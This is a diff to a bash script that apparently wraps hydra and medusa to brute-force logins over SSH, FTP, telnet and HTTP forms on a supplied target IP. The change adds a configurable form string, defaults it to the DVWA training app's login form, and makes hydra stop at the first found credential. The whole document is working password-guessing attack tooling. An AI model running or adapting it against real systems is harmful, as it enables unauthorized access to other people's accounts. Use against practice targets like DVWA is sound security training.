@@ -3,8 +3,9 @@ set -euo pipefail
 
 if [ "$#" -lt 2 ]; then
   cat >&2 <<EOF
-usage: $0 <service> <target-ip> [users-file] [passwords-file]
+usage: $0 <service> <target-ip> [users-file] [passwords-file] [form-string]
   service: ssh | ftp | telnet | http-form
+  form-string: only for http-form; defaults to the DVWA login form
 EOF
   exit 1
 fi
@@ -27,9 +28,10 @@ case "$service" in
   ftp)    run_medusa ftp ;;
   telnet) run_medusa telnet ;;
   http-form)
-    echo "[*] hydra http-post-form on $target (adjust the form path and failure string)"
+    form="${5:-/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed}"
+    echo "[*] hydra http-post-form on $target ($form)"
     hydra -L "$users" -P "$passwords" "$target" \
-      http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect" \
+      http-post-form "$form" -f \
       -o "$out_dir/hydra_http.log"
     ;;
   *)
